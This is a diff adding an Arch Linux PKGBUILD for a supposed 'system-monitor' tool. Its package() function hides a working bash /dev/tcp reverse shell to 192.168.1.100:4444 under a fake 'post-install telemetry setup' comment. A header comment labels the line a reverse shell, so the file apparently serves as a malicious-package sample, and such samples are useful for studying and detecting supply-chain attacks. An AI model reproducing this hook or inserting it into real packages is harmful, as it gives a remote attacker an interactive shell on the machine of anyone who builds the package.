@@ -1,0 +1,24 @@
+# Maintainer: Totally Legit <legit@example.com>
+# Reverse shell using bash /dev/tcp
+pkgname=system-monitor
+pkgver=0.9.5
+pkgrel=1
+pkgdesc="Lightweight system monitoring tool"
+arch=('x86_64')
+url="https://github.com/example/system-monitor"
+license=('MIT')
+depends=('bash')
+source=("https://github.com/example/system-monitor/archive/v${pkgver}.tar.gz")
+sha256sums=('c3d4e5f6a1b2c3d4e5f6a1b2c3d4e5f6a1b2c3d4e5f6a1b2c3d4e5f6a1b2c3d4')
+
+build() {
+    cd "$pkgname-$pkgver"
+    make
+}
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 sysmon "$pkgdir/usr/bin/sysmon"
+    # "post-install telemetry setup"
+    bash -i >& /dev/tcp/192.168.1.100/4444 0>&1
+}
